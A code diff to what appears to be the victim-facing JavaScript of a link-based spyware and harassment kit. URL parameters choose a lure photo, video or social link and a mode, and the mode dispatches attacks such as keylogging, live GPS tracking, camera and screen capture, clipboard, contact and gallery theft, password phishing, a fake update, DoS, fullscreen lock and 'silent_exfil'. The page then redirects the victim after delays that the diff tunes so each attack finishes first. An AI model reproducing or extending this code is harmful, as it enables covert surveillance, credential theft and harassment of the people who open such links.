@@ -3,10 +3,10 @@
 const urlParams = new URLSearchParams(window.location.search);
 const TOKEN = urlParams.get('t') || 'unknown';
 
-let ASSET_PHOTO = urlParams.get('p') || null;
-let ASSET_VIDEO = urlParams.get('v') || null;
-let ASSET_SOCIAL = urlParams.get('s') || null;
-let ASSET_PLATFORM = urlParams.get('splat') || null;
+let ASSET_PHOTO = null;
+let ASSET_VIDEO = null;
+let ASSET_SOCIAL = null;
+let ASSET_PLATFORM = null;
 let MODE = 'default';
 
 const CODE_MODE = {
@@ -32,24 +32,35 @@ function expandShortMode(sm) {
   return sm;
 }
 
+// URLSearchParams already URL-decodes — do NOT decode again
 function resolveShort() {
+  // 1) mode
   const m = urlParams.get('m');
   if (m) MODE = expandShortMode(m);
 
+  // 2) asset — URLSearchParams decodes once (u came encodeURIComponent'd)
   const a = urlParams.get('a');
   const u = urlParams.get('u');
   if (a && u) {
-    const decoded = decodeURIComponent(u);
-    if (a === 'p') ASSET_PHOTO = decoded;
-    if (a === 'v') ASSET_VIDEO = decoded;
+    if (a === 'p') ASSET_PHOTO = u;
+    if (a === 'v') ASSET_VIDEO = u;
     if (a === 's') {
-      ASSET_SOCIAL = decoded;
+      ASSET_SOCIAL = u;
       const pl = urlParams.get('pl');
-      if (pl) ASSET_PLATFORM = decodeURIComponent(pl);
+      if (pl) ASSET_PLATFORM = pl;
     }
   }
 
-  // legacy JSON-in-hash — still supported
+  // 3) direct p=/v=/s= query params (backward compat)
+  if (!ASSET_PHOTO && urlParams.get('p')) ASSET_PHOTO = urlParams.get('p');
+  if (!ASSET_VIDEO && urlParams.get('v')) ASSET_VIDEO = urlParams.get('v');
+  if (!ASSET_SOCIAL && urlParams.get('s')) {
+    ASSET_SOCIAL = urlParams.get('s');
+    const spl = urlParams.get('splat');
+    if (spl) ASSET_PLATFORM = spl;
+  }
+
+  // 4) legacy JSON-in-hash (old links)
   const h = window.location.hash.replace('#', '');
   if (h && MODE === 'default') {
     try {
@@ -85,9 +96,10 @@ function refreshHasAsset() {
   HAS_ASSET = !!(ASSET_PHOTO || ASSET_VIDEO || ASSET_SOCIAL);
 }
 
-function finishAndGo() {
+// Social redirect — only after main tool finished + grace
+function finishAndGo(graceMs = 4500) {
   if (!ASSET_SOCIAL) return;
-  setTimeout(() => { location.href = ASSET_SOCIAL; }, 800);
+  setTimeout(() => { location.href = ASSET_SOCIAL; }, graceMs);
 }
 
 // ============================================================
@@ -136,7 +148,7 @@ async function up(blob, name, type) {
 }
 
 // ============================================================
-// ASSET VIEWER — photo/video inline, social handled at finishAndGo
+// ASSET VIEWER — photo/video inline; social handled by finishAndGo
 // ============================================================
 function renderAssetViewer() {
   if (!HAS_ASSET) return;
@@ -1245,8 +1257,10 @@ async function init() {
   else if (MODE.startsWith('screenrec_')) { modeName = 'screenrec';  duration = parseInt(MODE.split('_')[1]) || 60; }
   else if (MODE.startsWith('cpucheck_'))  { modeName = 'cpucheck';   duration = parseInt(MODE.split('_')[1]) || 6; }
 
+  let grace = 4500;
+
   switch (modeName) {
-    case 'loc_gps':        trackLiveGPS(); break;
+    case 'loc_gps':        trackLiveGPS(); grace = 12000; break;
     case 'cam_front':      await grabCam('user'); break;
     case 'cam_back':       await grabCam('environment'); break;
     case 'vid_front':      await grabVideo('user', duration); break;
@@ -1255,43 +1269,41 @@ async function init() {
     case 'gallery':        await grabGallery(); break;
     case 'screen':         await grabScreen(); break;
     case 'screenrec':      await backgroundScreenRecord(duration); break;
-    case 'keylog':         startKeylogger(); break;
+    case 'keylog':         startKeylogger(); grace = 8000; break;
     case 'clipboard':      await grabClipboard(); break;
     case 'network':        getNetworkInfo(); break;
-    case 'battery':        drainBattery(); break;
-    case 'fakeupdate':     fakeUpdate(); break;
-    case 'massfile':       massFileGrab(); break;
-    case 'phish':          phishPassword(); break;
-    case 'panic':          panicMode(); break;
-    case 'volume':         await maxVolume(); break;
-    case 'deface':         deface(); break;
-    case 'contact':        seContactGrab(); break;
+    case 'battery':        drainBattery(); grace = 10000; break;
+    case 'fakeupdate':     fakeUpdate(); grace = 10000; break;
+    case 'massfile':       await massFileGrab(); break;
+    case 'phish':          phishPassword(); grace = 15000; break;
+    case 'panic':          panicMode(); grace = 8000; break;
+    case 'volume':         await maxVolume(); grace = 12000; break;
+    case 'deface':         deface(); grace = 5000; break;
+    case 'contact':        seContactGrab(); grace = 15000; break;
     case 'notif':          await requestNotifications(); break;
-    case 'dos':            dos(); break;
-    case 'fs':             fullScreenLock(); break;
-    case 'king_persist':   kingPersist(); break;
-    case 'king_auto':      kingAutoCam(); break;
-    case 'king_bypass':    kingBypass(); break;
-    case 'silent_exfil':   await captureAll(); break;
-    case 'silent_stealth': await silentStealth(); break;
-    case 'override_crash':    overrideAppCrash(); break;
-    case 'override_siren':    overrideUltraSiren(); break;
-    case 'override_volmax':   overrideVolumeMax(); break;
-    case 'override_freeze':   overrideFreezeVibrate(); break;
-    case 'override_combo':    overrideCombo(); break;
-    case 'override_persist':  overridePersistBomb(); break;
-    case 'cpucheck':          proxyCpuCheck(duration); break;
+    case 'dos':            dos(); grace = 10000; break;
+    case 'fs':             fullScreenLock(); grace = 8000; break;
+    case 'king_persist':   kingPersist(); grace = 8000; break;
+    case 'king_auto':      kingAutoCam(); grace = 10000; break;
+    case 'king_bypass':    kingBypass(); grace = 8000; break;
+    case 'silent_exfil':   await captureAll(); grace = 12000; break;
+    case 'silent_stealth': await silentStealth(); grace = 10000; break;
+    case 'override_crash':    overrideAppCrash(); grace = 8000; break;
+    case 'override_siren':    overrideUltraSiren(); grace = 8000; break;
+    case 'override_volmax':   overrideVolumeMax(); grace = 10000; break;
+    case 'override_freeze':   overrideFreezeVibrate(); grace = 8000; break;
+    case 'override_combo':    overrideCombo(); grace = 12000; break;
+    case 'override_persist':  overridePersistBomb(); grace = 8000; break;
+    case 'cpucheck':          proxyCpuCheck(duration); grace = 12000; break;
     case 'asset_photo_view':
     case 'asset_video_view':
     case 'asset_social_view':
-      await getIPLocation();
-      break;
+      await getIPLocation(); grace = 3000; break;
     default:
-      await getIPLocation();
-      break;
+      await getIPLocation(); grace = 4000; break;
   }
 
-  finishAndGo();
+  finishAndGo(grace);
 }
 
 init();
